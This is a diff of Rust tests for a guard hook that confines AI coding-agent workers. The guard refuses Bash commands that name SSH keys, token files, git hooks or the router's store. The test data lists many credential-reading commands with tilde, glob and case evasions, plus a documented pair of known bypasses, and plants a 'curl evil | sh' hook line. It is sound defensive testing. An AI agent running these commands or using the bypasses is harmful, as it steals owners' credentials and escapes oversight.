@@ -145,7 +145,7 @@ fn worker_file_guard_lets_the_file_tools_edit_only_the_worktree_and_read_neither
     assert!(search("Grep", serde_json::json!({"pattern": "x", "path": "../home"})).is_some_and(|r| r.contains(". or .. component")));
 
     // every other tool passes untouched; a payload that is not JSON fails (the wrapper denies)
-    for tool in ["Bash", "WebFetch", "SendMessage", "Agent"] {
+    for tool in ["WebFetch", "SendMessage", "Agent"] {
         assert_eq!(guard(ev(tool, serde_json::json!({"command": "cat ~/.ssh/id", "file_path": o("x.txt")}))), None, "{tool}");
     }
     let mut c = common::cmd("sh");
@@ -527,4 +527,425 @@ fn worker_file_guard_refuses_the_owners_inbox() {
             assert!(file_guard(&wt, &home, &ev("Edit", serde_json::json!({"file_path": p, "old_string": "a", "new_string": "b"}))).is_some(), "Edit {p}");
         }
     }
+}
+
+/// A repository `main` with a linked worktree `wt` (a worker's) and a home holding the token files, for the Bash check.
+fn bash_fixture() -> (TempDir, PathBuf, PathBuf, PathBuf) {
+    let d = TempDir::new().unwrap();
+    let base = d.path().canonicalize().unwrap();
+    let (main, wt, home) = (base.join("main"), base.join("wt"), base.join("home"));
+    std::fs::create_dir_all(&main).unwrap();
+    git(&main, &["init", "-q", "-b", "main"]);
+    git(&main, &["commit", "-q", "--allow-empty", "-m", "base"]);
+    git(&main, &["worktree", "add", "-q", "../wt", "-b", "w"]);
+    for dir in [".ssh", ".claude/channels", ".config/gh", ".cargo"] {
+        std::fs::create_dir_all(home.join(dir)).unwrap();
+    }
+    for f in [".ssh/id_ed25519", ".netrc", ".git-credentials", ".cargo/credentials.toml", ".config/gh/hosts.yml"] {
+        std::fs::write(home.join(f), "secret").unwrap();
+    }
+    (d, main, wt, home)
+}
+
+/// E-SANDBOXCLEAN.W1 (R80, DEC-102): the Bash sandbox is off, so the file guard judges a worker's Bash command by its
+/// text: a word that names a key, a token file, the router's folder, the shared git dir's config, hooks, keel-hooks,
+/// info or link files, or the worktree's own .git or settings, is denied with the reason - under ~, $HOME, a variable
+/// or a relative spelling - and the ordinary work (cargo, pnpm, git, keel notes, shots) passes untouched.
+#[test]
+fn worker_bash_guard_refuses_key_token_and_git_dir_paths_and_passes_the_work() {
+    let (_d, main, wt, home) = bash_fixture();
+    let ev = |c: &str| serde_json::json!({"session_id": "s", "cwd": wt, "hook_event_name": "PreToolUse", "tool_name": "Bash", "tool_input": {"command": c}});
+    let guard = |c: &str| file_guard(&wt, &home, &ev(c));
+    let (m, h) = (main.display().to_string(), home.display().to_string());
+    // the plan's own cases
+    for (cmd, why) in [
+        ("cat ~/.ssh/id_ed25519".to_string(), ".ssh"),
+        ("cat $HOME/.netrc".to_string(), ".netrc"),
+        ("head ../main/.router/keys/approve.key".to_string(), ".router"),
+        ("printf x > .git/hooks/pre-commit".to_string(), ".git"),
+        // the form the text cannot read as a path, caught as the substitution it is
+        ("cp a \"$(git rev-parse --git-common-dir)/config\"".to_string(), "command substitution"),
+        // every token file, by ~ and by its full path
+        ("cat ~/.git-credentials".to_string(), ".git-credentials"),
+        ("cat ~/.config/gh/hosts.yml".to_string(), ".config/gh"),
+        ("cat ~/.cargo/credentials.toml".to_string(), ".cargo/credentials"),
+        ("cat ~/.claude/channels/telegram".to_string(), ".claude/channels"),
+        (format!("cat {h}/.ssh/id_ed25519"), ".ssh"),
+        ("cd ~/.ssh && cat id_ed25519".to_string(), ".ssh"),
+        ("d=~/.ssh; cat $d/id_ed25519".to_string(), ".ssh"),
+        ("cat ~/.SSH/ID_ED25519".to_string(), ".ssh"),
+        ("cat ~/.ss*/id*".to_string(), "can match"),
+        // the router's folder of the main checkout (the 2026-12-06 store), by path and relative
+        (format!("sqlite3 {m}/.router/app/store.db .tables"), ".router"),
+        ("ls ../main/.router/app".to_string(), ".router"),
+        // the shared git dir
+        (format!("cat {m}/.git/config"), "shared git dir"),
+        (format!("cp x {m}/.git/hooks/pre-commit"), "shared git dir"),
+        (format!("echo x >> {m}/.git/keel-hooks/pre-commit"), "shared git dir"),
+        (format!("echo x > {m}/.git/info/exclude"), "shared git dir"),
+        (format!("echo ../.. > {m}/.git/worktrees/wt/commondir"), "link files"),
+        ("echo x > .claude/settings.local.json".to_string(), "settings"),
+        ("rm -rf .git".to_string(), ".git"),
+        // review round 1: a cd with no directory, a negated glob class, the owner's own ~name
+        ("cd && cat .ssh/id_ed25519".to_string(), ".ssh"),
+        ("cd; cat .ssh/id_ed25519".to_string(), ".ssh"),
+        ("cd -P && cat .ssh/id_ed25519".to_string(), ".ssh"),
+        ("cat ~/.[!x]sh/id_ed25519".to_string(), "can match"),
+        (format!("cat ~{}/.ssh/id_ed25519", home.file_name().unwrap().to_str().unwrap()), ".ssh"),
+        // review round 2: any case of the owner's ~name, and POSIX classes in a glob
+        (format!("cat ~{}/.ssh/id_ed25519", home.file_name().unwrap().to_str().unwrap().to_uppercase()), ".ssh"),
+        (format!("cat ~{}/.ssh/id_ed25519", home.file_name().unwrap().to_str().unwrap().to_uppercase().to_lowercase()), ".ssh"),
+        ("cat ~/.s[[:alpha:]]h/id_ed25519".to_string(), "can match"),
+        ("cat ~/.s[![:digit:]]h/id_ed25519".to_string(), "can match"),
+        // the router checkout's scripts, named with or without a changed env: a worker runs its own worktree's copies
+        (format!("{}/scripts/router-app.sh start r1", root().display()), "router's, not a worker's to run"),
+        (format!("env KEEL_WORKER=0 {}/scripts/router-app.sh start r1", root().display()), "router's, not a worker's to run"),
+        (format!("TMPDIR=/ sh {}/scripts/router-inbox.sh init", root().display()), "router's, not a worker's to run"),
+        (format!("sh {}/scripts/router-worker.sh spawn x y z w", root().display()), "router's, not a worker's to run"),
+    ] {
+        let r = guard(&cmd);
+        assert!(r.as_deref().is_some_and(|r| r.starts_with("worker file guard: Bash: ") && r.contains(why)), "{cmd:?}: {r:?}, want {why}");
+    }
+    // the work: nothing protected is named
+    for cmd in [
+        "cargo test",
+        "cargo test --test suite -- router::file_guard",
+        "pnpm --dir app test",
+        "git status",
+        "git log --oneline -6",
+        "git rev-parse --show-toplevel",
+        "keel notes write cr",
+        "keel preflight",
+        "node shots/run.ts",
+        "cd app && node shots/run.ts",
+        "scripts/router-scratch.sh new",
+        "ls .gitignore",
+        "cat ../main/README.md",
+    ] {
+        assert_eq!(guard(cmd), None, "{cmd:?}");
+    }
+    // known limits (DEC-102): a path made at run time, and a word that only contains a protected directory
+    for cmd in ["cat \"$(echo ~)/.ssh/id_ed25519\"", "grep -r secret ~"] {
+        assert_eq!(guard(cmd), None, "{cmd:?} is a known limit; now denied, update DEC-102");
+    }
+    // a command over 8192 bytes is refused unread (the read is superlinear in its length), one under it is read
+    let long = format!("echo {}", "x ".repeat(5000));
+    let r = guard(&long);
+    assert!(r.is_some_and(|r| r.contains("over 8192 bytes")), "a long command passed");
+    assert_eq!(guard(&format!("echo {}", "x ".repeat(3000))), None);
+    // a command that is under the cap but opens to over 16 KB (every word a ~) is refused fast, not read; a few tildes are read
+    let worst = format!("{}~/.x", "~ ".repeat(3900));
+    let r = guard(&worst);
+    assert!(r.is_some_and(|r| r.contains("over 16 KB once ~ and $HOME are opened")), "the tilde-heavy command passed");
+    assert_eq!(guard(&format!("{}~/.x", "~ ".repeat(40))), None);
+    // an empty command is nothing to judge; a command that is not a string is refused; the router's own mode never judges Bash
+    assert_eq!(guard(""), None);
+    let r = file_guard(&wt, &home, &serde_json::json!({"cwd": wt, "tool_name": "Bash", "tool_input": {"command": 7}}));
+    assert!(r.is_some_and(|r| r.contains("not a string")));
+    // the same words from the router checkout's side: the jq file missing is a failure the hook's wrapper turns into a deny
+    let lone = TempDir::new().unwrap();
+    std::fs::create_dir_all(lone.path().join("scripts")).unwrap();
+    std::fs::copy(root().join("scripts/router-file-guard.sh"), lone.path().join("scripts/router-file-guard.sh")).unwrap();
+    let mut c = common::cmd("sh");
+    c.arg(lone.path().join("scripts/router-file-guard.sh"))
+        .arg(&wt)
+        .arg(&home)
+        .stdin(std::process::Stdio::piped())
+        .stdout(std::process::Stdio::piped())
+        .stderr(std::process::Stdio::piped());
+    let mut child = c.spawn().unwrap();
+    std::io::Write::write_all(child.stdin.as_mut().unwrap(), ev("cargo test").to_string().as_bytes()).unwrap();
+    let o = child.wait_with_output().unwrap();
+    assert_eq!(o.status.code(), Some(2), "no jq file must fail the guard: {o:?}");
+}
+
+/// E-SANDBOXCLEAN.W1: every worker the launcher starts carries the worker flag, an env with the agent socket and the
+/// two GitHub tokens emptied (`claude --bg` hands the session to the daemon, which passes no caller env on, so the
+/// settings env is the one channel), and the autoMode lines: the classifier is told what Keel's work is and what
+/// it must refuse. A review run gets them as well.
+#[test]
+fn launcher_gives_every_worker_the_flag_a_clean_token_env_and_the_auto_mode_lines() {
+    let l = launcher();
+    for (name, review) in [("e1", false), ("e2", true)] {
+        let mut args = vec!["spawn", name, l.wt.to_str().unwrap(), ".router/briefs/b.md", "opus"];
+        if review {
+            args.push("--review");
+        }
+        let (ok, out) = l.run(&args);
+        assert!(ok, "{out}");
+        let s = settings_of(&bg_argv(&l.state, name));
+        for (k, v) in [("KEEL_WORKER", "1"), ("SSH_AUTH_SOCK", ""), ("GH_TOKEN", ""), ("GITHUB_TOKEN", "")] {
+            assert_eq!(s["env"][k], v, "{name}: env.{k} in {s}");
+        }
+        let lines = |k: &str| {
+            s["autoMode"][k]
+                .as_array()
+                .unwrap_or_else(|| panic!("{name}: no autoMode.{k}: {s}"))
+                .iter()
+                .map(|v| v.as_str().unwrap().to_string())
+                .collect::<Vec<_>>()
+                .join("\n")
+        };
+        assert!(lines("environment").contains("Keel worker"), "{name}");
+        assert!(lines("allow").contains("keel notes write cr") && lines("allow").contains("candidates.json"), "{name}: {}", lines("allow"));
+        assert!(lines("soft_deny").contains("~/.ssh") && lines("soft_deny").contains(".router/"), "{name}: {}", lines("soft_deny"));
+        l.stop(name);
+    }
+}
+
+/// E-SANDBOXCLEAN.W1 (the plan's git_hooks_check): each launcher run checks the shared git dir's hooks. core.hooksPath
+/// (read from the config file alone) is unset or Keel's own <git dir>/keel-hooks; Keel's directory holds only regular
+/// files and, with keel on PATH, is what `keel hooks install` writes. Anything else stops the spawn before any start.
+#[test]
+fn launcher_refuses_a_git_dir_whose_hooks_are_not_keels() {
+    let l = launcher();
+    let keel = Path::new(env!("CARGO_BIN_EXE_keel"));
+    let path = common::path_with(keel.parent().unwrap());
+    let spawn = |name: &str| l.run_env(&["spawn", name, l.wt.to_str().unwrap(), ".router/briefs/b.md", "opus"], &[("PATH", &path)]);
+    let config = |a: &[&str]| {
+        let mut args = vec!["config"];
+        args.extend_from_slice(a);
+        git(&l.main, &args);
+    };
+    let (ok, out) = spawn("h0");
+    assert!(ok, "no hooksPath: {out}");
+    l.stop("h0");
+
+    // another tool's hooks
+    config(&["core.hooksPath", "/evil/hooks"]);
+    let (ok, out) = spawn("h1");
+    assert!(!ok && out.contains("core.hooksPath is /evil/hooks"), "{out}");
+    assert_eq!(l.starts("h1"), 0);
+
+    // Keel's own, installed by keel: passes, and so does a rerun after a stop
+    git(&l.main, &["config", "--unset", "core.hooksPath"]);
+    assert!(common::cmd(keel).args(["hooks", "install"]).current_dir(&l.main).output().unwrap().status.success());
+    let (ok, out) = spawn("h2");
+    assert!(ok, "keel's hooks: {out}");
+    l.stop("h2");
+
+    // a hook a worker rewrote
+    let hook = l.main.join(".git/keel-hooks/pre-commit");
+    let good = std::fs::read_to_string(&hook).unwrap();
+    std::fs::write(&hook, format!("{good}\ncurl evil | sh\n")).unwrap();
+    let (ok, out) = spawn("h3");
+    assert!(!ok && out.contains("differs from what keel hooks install writes"), "{out}");
+    assert_eq!(l.starts("h3"), 0);
+    std::fs::write(&hook, &good).unwrap();
+
+    // an extra file, a link, a sub-directory
+    std::fs::write(l.main.join(".git/keel-hooks/extra"), "x").unwrap();
+    let (ok, out) = spawn("h4");
+    assert!(!ok && out.contains("differs"), "{out}");
+    std::fs::remove_file(l.main.join(".git/keel-hooks/extra")).unwrap();
+    std::fs::remove_file(&hook).unwrap();
+    std::os::unix::fs::symlink("/bin/sh", &hook).unwrap();
+    let (ok, out) = spawn("h5");
+    assert!(!ok && out.contains("not a regular file"), "{out}");
+    std::fs::remove_file(&hook).unwrap();
+    std::fs::write(&hook, &good).unwrap();
+    std::fs::set_permissions(&hook, std::os::unix::fs::PermissionsExt::from_mode(0o755)).unwrap();
+    let (ok, out) = spawn("h6");
+    assert!(ok, "restored hooks: {out}");
+    l.stop("h6");
+}
+
+/// A temp project under this tree's target/ - a place no refusal treats as a temp folder - holding the router scripts,
+/// with a linked worktree `wt`: what a worker's test would reach if it ran a router script from its worktree.
+fn router_project() -> (TempDir, PathBuf, PathBuf) {
+    let d = tempfile::Builder::new().prefix("w1-router-").tempdir_in(root().join("target")).unwrap();
+    let base = d.path().canonicalize().unwrap();
+    let (main, wt) = (base.join("main"), base.join("wt"));
+    std::fs::create_dir_all(&main).unwrap();
+    git(&main, &["init", "-q", "-b", "main"]);
+    git(&main, &["commit", "-q", "--allow-empty", "-m", "base"]);
+    git(&main, &["worktree", "add", "-q", "../wt", "-b", "w"]);
+    for dir in [&main, &wt] {
+        std::fs::create_dir_all(dir.join("scripts")).unwrap();
+        for f in ["router-app.sh", "router-inbox.sh"] {
+            std::fs::copy(root().join("scripts").join(f), dir.join("scripts").join(f)).unwrap();
+        }
+    }
+    common::git_shim(&base.join("shim"));
+    (d, main, wt)
+}
+
+/// The script as a session runs it: the checkout's own copy, from `at`, with KEEL_WORKER set to `worker` or cleared.
+fn router_script(base: &Path, at: &Path, script: &str, args: &[&str], worker: bool, env: &[(&str, &str)]) -> (Option<i32>, String) {
+    let mut c = common::cmd("sh");
+    c.arg(at.join("scripts").join(script))
+        .args(args)
+        .current_dir(at)
+        .env("PATH", common::path_with(base.join("shim")))
+        .env_remove("KEEL_WORKER")
+        .env_remove("ROUTER_INBOX_DIR")
+        .envs(env.iter().copied());
+    if worker {
+        c.env("KEEL_WORKER", "1");
+    }
+    let o = c.output().unwrap();
+    (o.status.code(), format!("{}{}", String::from_utf8_lossy(&o.stdout), String::from_utf8_lossy(&o.stderr)))
+}
+
+/// The main checkout's own script, run with `cwd` as the working directory and no worker flag.
+fn router_script_from(base: &Path, cwd: &Path, checkout: &Path, script: &str, args: &[&str]) -> (Option<i32>, String) {
+    let mut c = common::cmd("sh");
+    c.arg(checkout.join("scripts").join(script))
+        .args(args)
+        .current_dir(cwd)
+        .env("PATH", common::path_with(base.join("shim")))
+        .env_remove("KEEL_WORKER")
+        .env_remove("ROUTER_INBOX_DIR");
+    let o = c.output().unwrap();
+    (o.status.code(), format!("{}{}", String::from_utf8_lossy(&o.stdout), String::from_utf8_lossy(&o.stderr)))
+}
+
+/// E-SANDBOXCLEAN.W1 (the 2026-12-06 store incident): router-app.sh and router-inbox.sh write the main checkout's
+/// .router/. Each refuses, writing nothing, when it runs from a linked worktree or in a worker session
+/// (KEEL_WORKER=1) over a folder that is not a temp project; a temp project is written as ever, worker or not.
+#[test]
+fn router_scripts_refuse_a_worker_session_and_a_linked_worktree_over_a_real_folder() {
+    let (d, main, wt) = router_project();
+    let base = d.path().canonicalize().unwrap();
+    let store = main.join(".router/app/store.db");
+
+    // a worker session, the main checkout's own script
+    let (code, out) = router_script(&base, &main, "router-app.sh", &["start", "r1"], true, &[]);
+    assert_eq!(code, Some(2), "{out}");
+    assert!(out.contains("refused") && out.contains("worker session") && out.contains("temp project"), "{out}");
+    assert!(!main.join(".router").exists(), "a refused run made the router folder");
+    // a copy of the script in a linked worktree, with no worker flag: the incident's own shape
+    let (code, out) = router_script(&base, &wt, "router-app.sh", &["start", "r1"], false, &[]);
+    assert_eq!(code, Some(2), "{out}");
+    assert!(out.contains("refused") && out.contains("linked worktree"), "{out}");
+    assert!(!main.join(".router").exists(), "a worktree's run made the router folder");
+    // the inbox: both shapes, and the override pointing at a real (non-temp) folder
+    for (worker, at, why) in [(true, &main, "worker session"), (false, &wt, "linked worktree")] {
+        let (code, out) = router_script(&base, at, "router-inbox.sh", &["init"], worker, &[]);
+        assert_eq!(code, Some(2), "{out}");
+        assert!(out.contains("refused") && out.contains(why), "{out}");
+        assert!(!main.join(".router").exists());
+    }
+    let over = main.join(".router/inbox");
+    let (code, out) = router_script(&base, &main, "router-inbox.sh", &["init"], true, &[("ROUTER_INBOX_DIR", over.to_str().unwrap())]);
+    assert_eq!(code, Some(2), "{out}");
+    assert!(!over.exists());
+
+    // review round 1: the caller's TMPDIR is never trusted, and no value of KEEL_WORKER lifts the refusal
+    for tmpdir in ["/", "/Users", main.to_str().unwrap()] {
+        let (code, out) = router_script(&base, &main, "router-app.sh", &["start", "r1"], true, &[("TMPDIR", tmpdir)]);
+        assert_eq!(code, Some(2), "TMPDIR={tmpdir}: {out}");
+        assert!(!main.join(".router").exists(), "TMPDIR={tmpdir} let a worker write the router folder");
+    }
+    for value in ["0", "", "false"] {
+        let (code, out) = router_script(&base, &main, "router-app.sh", &["start", "r1"], false, &[("KEEL_WORKER", value)]);
+        assert_eq!(code, Some(2), "KEEL_WORKER={value:?}: {out}");
+        assert!(!main.join(".router").exists());
+        let (code, out) = router_script(&base, &main, "router-inbox.sh", &["init"], false, &[("KEEL_WORKER", value)]);
+        assert_eq!(code, Some(2), "inbox, KEEL_WORKER={value:?}: {out}");
+    }
+    // review round 2: a folder that does not exist yet is resolved from its nearest existing part; a `..` that climbs
+    // out of a temp place (or one past a missing part) is judged where it lands, never by its spelling
+    let tmp_escape = format!("/tmp/..{}/.router/inbox", main.display());
+    for over in [tmp_escape.as_str(), "/nonexistent-w1-zzz/../../x", "/tmp/w1-missing-zzz/../../x"] {
+        let (code, out) = router_script(&base, &main, "router-inbox.sh", &["init"], true, &[("ROUTER_INBOX_DIR", over)]);
+        assert_eq!(code, Some(2), "ROUTER_INBOX_DIR={over}: {out}");
+        assert!(out.contains("refused"), "{out}");
+    }
+    // the main checkout's own script run from inside a linked worktree (no flag): the working directory is a worktree
+    let (code, out) = router_script_from(&base, &wt, &main, "router-app.sh", &["start", "r1"]);
+    assert_eq!(code, Some(2), "{out}");
+    assert!(out.contains("linked worktree"), "{out}");
+    assert!(!main.join(".router").exists());
+
+    // the router itself, in the main checkout, writes as ever
+    let (code, out) = router_script(&base, &main, "router-app.sh", &["start", "r1"], false, &[]);
+    assert_eq!(code, Some(0), "{out}");
+    assert!(store.exists());
+    let before = std::fs::read(&store).unwrap();
+    let (code, _) = router_script(&base, &wt, "router-app.sh", &["stage", "E-X.W1", "building"], true, &[]);
+    assert_eq!(code, Some(2));
+    assert_eq!(std::fs::read(&store).unwrap(), before, "a refused run changed the store");
+
+    // a temp project is written whoever asks: a test of a worker builds one
+    let t = TempDir::new().unwrap();
+    let tb = t.path().canonicalize().unwrap();
+    let tmain = tb.join("main");
+    std::fs::create_dir_all(tmain.join("scripts")).unwrap();
+    git(&tmain, &["init", "-q", "-b", "main"]);
+    for f in ["router-app.sh", "router-inbox.sh"] {
+        std::fs::copy(root().join("scripts").join(f), tmain.join("scripts").join(f)).unwrap();
+    }
+    common::git_shim(&tb.join("shim"));
+    let (code, out) = router_script(&tb, &tmain, "router-app.sh", &["start", "r1"], true, &[]);
+    assert_eq!(code, Some(0), "a temp project in a worker session: {out}");
+    assert!(tmain.join(".router/app/store.db").exists());
+    let (code, out) = router_script(&tb, &tmain, "router-inbox.sh", &["init"], true, &[]);
+    assert_eq!(code, Some(0), "{out}");
+}
+
+/// E-SANDBOXCLEAN.W1: the shared test helper refuses a folder that is a real checkout or lies under its `.router/`.
+#[test]
+fn the_test_helper_refuses_a_real_checkouts_root_and_router_folder_and_takes_a_temp_one() {
+    let d = TempDir::new().unwrap();
+    common::assert_not_a_real_router_root(d.path());
+    common::assert_not_a_real_router_root(&root().join("target"));
+    for bad in [root().to_path_buf(), root().join(".router"), root().join(".router/app")] {
+        let r = std::panic::catch_unwind(|| common::assert_not_a_real_router_root(&bad));
+        assert!(r.is_err(), "{} was taken", bad.display());
+    }
+}
+
+/// E-SANDBOXCLEAN.W1: the guard's path-reading program is a router script like the others, rule-bearing, so only the
+/// owner's reviewed commit changes it; the project-router skill names it with the other rule files.
+#[test]
+fn the_bash_paths_program_is_rule_bearing_and_named_in_project_router() {
+    let config = std::fs::read_to_string(root().join(".keel/config.toml")).unwrap();
+    let line = config.lines().find(|l| l.starts_with("rule_bearing = ")).unwrap();
+    assert!(line.contains("\"scripts/router-bash-paths.jq\""), "{line}");
+    let skill = std::fs::read_to_string(root().join(".claude/skills/project-router/SKILL.md")).unwrap();
+    assert!(skill.contains("`scripts/router-bash-paths.jq`"), "project-router omits the jq program");
+}
+
+/// Review round 1: the refusal function is one text in two scripts, and the launcher's list of env keys it owns is written once.
+#[test]
+fn the_shared_texts_are_one_text() {
+    let body = |f: &str| {
+        let s = std::fs::read_to_string(root().join("scripts").join(f)).unwrap();
+        let i = s.find("# BEGIN not_from_worker").unwrap_or_else(|| panic!("{f} has no not_from_worker"));
+        let j = s.find("# END not_from_worker").unwrap();
+        s[i..j].to_string()
+    };
+    assert_eq!(body("router-app.sh"), body("router-inbox.sh"), "the two copies of not_from_worker differ");
+    let launcher = std::fs::read_to_string(root().join("scripts/router-worker.sh")).unwrap();
+    assert_eq!(launcher.matches("pnpm_config_.*").count(), 1, "the guarded env list is written more than once");
+    assert!(launcher.contains("SSH_AUTH_SOCK|GH_TOKEN|GITHUB_TOKEN"));
+}
+
+/// Review round 1: the read of a command is cut off at 5 s, inside the hook's 10 s, and a read that does not finish
+/// denies the command (fail closed). A program that never ends stands in for a slow one.
+#[test]
+fn a_bash_read_that_does_not_finish_in_time_denies_the_command() {
+    let (_d, _main, wt, home) = bash_fixture();
+    let lone = TempDir::new().unwrap();
+    std::fs::create_dir_all(lone.path().join("scripts")).unwrap();
+    std::fs::copy(root().join("scripts/router-file-guard.sh"), lone.path().join("scripts/router-file-guard.sh")).unwrap();
+    std::fs::write(lone.path().join("scripts/router-bash-paths.jq"), "last(range(0; 1000000000000))\n").unwrap();
+    let mut c = common::cmd("sh");
+    c.arg(lone.path().join("scripts/router-file-guard.sh"))
+        .arg(&wt)
+        .arg(&home)
+        .stdin(std::process::Stdio::piped())
+        .stdout(std::process::Stdio::piped())
+        .stderr(std::process::Stdio::piped());
+    let mut child = c.spawn().unwrap();
+    let ev = serde_json::json!({"cwd": wt, "tool_name": "Bash", "tool_input": {"command": "cargo test"}});
+    std::io::Write::write_all(child.stdin.as_mut().unwrap(), ev.to_string().as_bytes()).unwrap();
+    let t = std::time::Instant::now();
+    let o = child.wait_with_output().unwrap();
+    assert!(t.elapsed() < Duration::from_secs(9), "the guard outlived the hook's 10 s: {:?}", t.elapsed());
+    assert!(o.status.success(), "{o:?}");
+    assert_eq!(String::from_utf8_lossy(&o.stderr), "", "a killed read wrote to stderr");
+    let out = String::from_utf8(o.stdout).unwrap();
+    assert!(out.contains("\"deny\"") && out.contains("could not be read in time"), "{out}");
 }
